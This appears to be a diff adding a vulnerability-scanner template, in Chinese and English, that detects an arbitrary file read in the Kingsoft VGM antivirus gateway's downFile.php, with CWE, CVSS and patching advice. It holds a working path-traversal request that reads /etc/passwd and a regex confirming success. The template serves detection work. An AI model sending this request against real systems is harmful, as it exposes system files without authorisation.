@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-kingsoft-vgm-downfile-fileread
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/downFile.php?filename=../../../../etc/passwd"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "filename 参数未过滤，穿越读取 /etc/passwd"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -100
+    Target: body
+    Condition: regex
+    Content: |-
+      root:[^:\r\n]*:0:0
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 金山VGM防毒墙
+Lang:
+  - php
+Tags:
+  - file-read
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金山VGM防毒墙 downFile.php 任意文件读取漏洞
+    Description: |
+      金山 VGM 防毒墙 /downFile.php 的 filename 参数未做路径校验，可穿越读取系统任意文件。
+      判定依据：读取 /etc/passwd 时响应包含 root:x:0:0 格式记录。
+      已知边界：附件方式返回时仍可匹配 body。
+    Solution: |
+      对 filename 参数做白名单校验；升级官方补丁。
+  en:
+    Name: Kingsoft VGM downFile.php Arbitrary File Read
+    Description: |
+      The filename parameter of downFile.php lacks validation, allowing traversal reads. Detection: response contains a passwd record like root:x:0:0.
+      Known limits: attachment responses still match body.
+    Solution: |
+      Whitelist the filename parameter; apply patches.
